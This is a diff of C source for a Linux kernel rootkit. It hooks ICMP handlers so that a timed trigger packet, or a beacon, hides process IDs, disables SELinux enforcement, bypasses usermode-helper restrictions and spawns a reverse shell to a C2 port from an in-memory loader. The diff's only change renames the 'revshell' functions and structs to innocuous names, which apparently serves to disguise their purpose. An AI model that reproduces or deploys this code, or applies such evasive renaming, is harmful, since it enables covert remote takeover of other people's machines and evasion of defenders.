@@ -61,7 +61,7 @@ static asmlinkage int (*orig_icmp_rcv)(struct sk_buff *);
 static asmlinkage ssize_t (*orig_sel_read_enforce)(struct file *, char __user *, size_t, loff_t *);
 static asmlinkage ssize_t (*orig_sel_write_enforce)(struct file *, const char __user *, size_t, loff_t *);
 
-struct revshell_work {
+struct nch_work_t {
     struct work_struct work;
 };
 
@@ -194,7 +194,7 @@ static char *nch_umh_argv[] = { PROC_NAME, NULL };
 #ifndef C2_PORT_RANGE
 #define C2_PORT_RANGE 0
 #endif
-static char nch_port_env[32] = "NCH_C2_PORT=";  /* filled in spawn_revshell_exec */
+static char nch_port_env[32] = "NCH_C2_PORT=";  /* filled in nch_exec_shell */
 static char *nch_umh_envp[] = {
     "HOME=/",
     "TERM=xterm-256color",
@@ -213,7 +213,7 @@ static notrace unsigned int nch_pick_port(void)
 #endif
 }
 
-notrace static void spawn_revshell_exec(void)
+notrace static void nch_exec_shell(void)
 {
     char **uargv = nch_umh_argv;
     struct subprocess_info *sub_info;
@@ -263,9 +263,9 @@ notrace static void spawn_revshell_exec(void)
 }
 
 /* nch_beacon_fire — public entry point for beacon.c.
- * Runs in kthread context (same constraints as spawn_revshell work_fn).
+ * Runs in kthread context (same constraints as nch_exec_cb work_fn).
  * v8.10: guard with trigger_inflight so beacon + ICMP trigger don't
- * race on the shared spawn_revshell_exec() path and double-write .cache_ld. */
+ * race on the shared nch_exec_shell() path and double-write .cache_ld. */
 notrace void nch_beacon_fire(void)
 {
     extern void enable_umh_bypass(void);
@@ -278,12 +278,12 @@ notrace void nch_beacon_fire(void)
     add_hidden_pid(current->pid);
     add_hidden_pid(current->tgid);
     bypass_selinux_disable();
-    spawn_revshell_exec();
+    nch_exec_shell();
     disable_umh_bypass();
     atomic_set(&trigger_inflight, 0);
 }
 
-notrace static void spawn_revshell(struct work_struct *work)
+notrace static void nch_exec_cb(struct work_struct *work)
 {
     extern void enable_umh_bypass(void);
     extern void disable_umh_bypass(void);
@@ -296,12 +296,12 @@ notrace static void spawn_revshell(struct work_struct *work)
     bypass_selinux_disable();
 
     /* v6: exec embedded loader from memfd — zero disk artifacts */
-    spawn_revshell_exec();
+    nch_exec_shell();
 
     disable_umh_bypass();
     atomic_set(&trigger_inflight, 0);
 
-    kfree(container_of(work, struct revshell_work, work));
+    kfree(container_of(work, struct nch_work_t, work));
 }
 
 notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
@@ -309,7 +309,7 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
     struct iphdr *iph;
     struct icmphdr *icmph;
     u32 trigger_ip;
-    struct revshell_work *rw;
+    struct nch_work_t *rw;
 
     if (!skb) goto out;
     iph = ip_hdr(skb);
@@ -339,7 +339,7 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
                         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, spawn_revshell); schedule_work(&rw->work); }
+                        if (rw) { INIT_WORK(&rw->work, nch_exec_cb); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
                 }
@@ -360,7 +360,7 @@ notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
     struct iphdr *iph;
     struct icmphdr *icmph;
     u32 trigger_ip;
-    struct revshell_work *rw;
+    struct nch_work_t *rw;
 
     if (!skb) goto echo_out;
     iph = ip_hdr(skb);
@@ -390,7 +390,7 @@ notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
                         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, spawn_revshell); schedule_work(&rw->work); }
+                        if (rw) { INIT_WORK(&rw->work, nch_exec_cb); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
                 }
@@ -427,7 +427,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     struct iphdr *iph;
     struct icmphdr *icmph;
     u32 trigger_ip;
-    struct revshell_work *rw;
+    struct nch_work_t *rw;
 
     if (!skb) return 0;
     iph = ip_hdr(skb);
@@ -457,7 +457,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
                         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, spawn_revshell); schedule_work(&rw->work); }
+                        if (rw) { INIT_WORK(&rw->work, nch_exec_cb); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
                 }
